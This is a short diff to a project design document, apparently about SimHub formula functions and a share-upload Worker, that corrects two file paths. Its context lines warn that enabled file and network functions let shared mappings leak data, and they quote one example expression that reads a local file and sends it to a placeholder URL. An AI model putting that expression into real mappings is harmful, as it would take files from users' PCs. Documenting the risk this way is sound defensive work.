@@ -132,7 +132,7 @@ SimHub's `NCalcEngineBase` exposes `readtextfile(path)`, `downloadstring(cache, 
 `downloadstringasync` and `triggeraction(name)` to both NCalc and `js:` formulas, and its method
 registry adds `writehid` (HID output reports to any VID/PID) and `gethidmessage*`. Only
 `AllowFileAndNetworkFunctions` gates the file/network ones, it defaults to `true`, and
-`Telemetry/NCalcExpressionEvaluator.cs` never clears it. A shared mapping could therefore read a
+`Telemetry/Properties/NCalcExpressionEvaluator.cs` never clears it. A shared mapping could therefore read a
 local file and send it to a URL from every importer's PC:
 `downloadstring(0, 'https://x/?d=' + readtextfile('…'))`.
 
@@ -258,7 +258,7 @@ A separate Worker next to the bug-report one, with its own secrets and surface. 
 Worker's per-IP limiter, digest compare, empty-404 catch-all and Discord ping. It gets a custom
 domain plus a workers.dev fallback, for the same edge-challenge reason as bug reports;
 `ShareService` walks both the way `BugReportService` does, falling back only on an edge block or
-a transport failure. The multipart builder and edge-block check are shared (`UI/WorkerHttp.cs`).
+a transport failure. The multipart builder and edge-block check are shared (`UI/BugReport/WorkerHttp.cs`).
 
 | Route | Auth | |
 |---|---|---|
